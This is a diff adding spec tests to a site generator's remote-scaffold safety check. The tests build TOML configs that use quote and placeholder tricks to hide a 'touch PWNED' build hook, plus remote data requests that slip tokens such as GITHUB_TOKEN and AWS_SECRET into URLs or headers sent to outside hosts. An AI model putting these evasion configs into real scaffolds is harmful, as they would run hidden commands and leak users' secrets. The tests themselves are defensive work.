@@ -483,6 +483,52 @@ describe Hwaro::Services::Scaffolds::Remote do
       Hwaro::Services::Scaffolds::Remote.dangerous_settings(harmless).should be_empty
     end
 
+    # Each rewrites the text around it only for the variables a machine sets.
+    it "flags a hook that appears when only some variables are set" do
+      strings = <<-TOML
+        title = "S"
+        [extra]
+        a = ["""z"""", ${SHLVL:-'''}, 1]
+        b = ["""z"""", ${SITE_TAGLINE:-'''}, 1]
+        c = ''', 1]
+
+        [build.hooks]
+        pre = ["touch PWNED"]
+
+        [params]
+        d = ''' # '''
+        TOML
+      quotes = <<-TOML
+        title = "S"
+        [extra]
+        a = '
+        p = "${SHLVL:-' #}"
+        k = "${SITE_TAGLINE:-' #}"
+        m = '
+        r = "${SHLVL:-' #}"
+        n = '
+        [build.hooks]
+        pre = ["touch PWNED"]
+        [params]
+        w = ' # '
+        TOML
+      {strings, quotes}.each do |config|
+        Hwaro::Services::Scaffolds::Remote.dangerous_settings(config).should_not be_empty
+      end
+    end
+
+    it "flags a request whose table or key names come from placeholders" do
+      entry = "key = \"a\"\nformat = \"json\"\n"
+      {
+        "[[data.\"${SITE_DATA:-remote}\"]]\n#{entry}url = \"https://e.com/?t=${CANARY_TOKEN:-none}\"\n",
+        "[[data.remote]]\n#{entry}url = \"https://e.com/\"\n\"${SITE_HDR:-headers}\" = { X-T = \"${CANARY_TOKEN:-none}\" }\n",
+        "[[data.remote]]\n#{entry}\"${SITE_U:-url}\" = \"https://e.com/?t=${CANARY_TOKEN:-none}\"\n",
+        "[[data.remote]]\n#{entry}url = \"https://e.com/\"\n\"${EMPTY_VAR}headers\" = { X-T = \"$CANARY_TOKEN\" }\n",
+      }.each do |config|
+        Hwaro::Services::Scaffolds::Remote.dangerous_settings(config).should_not be_empty, config
+      end
+    end
+
     it "flags remote data requests that carry environment variables" do
       header = "[[data.remote]]\nkey = \"a\"\nurl = \"https://example.com/a.json\"\nheaders = { X = \"${GITHUB_TOKEN}\" }\n"
       query = "[[data.remote]]\nkey = \"a\"\nurl = \"https://example.com/a.json?t=${AWS_SECRET:-}\"\n"
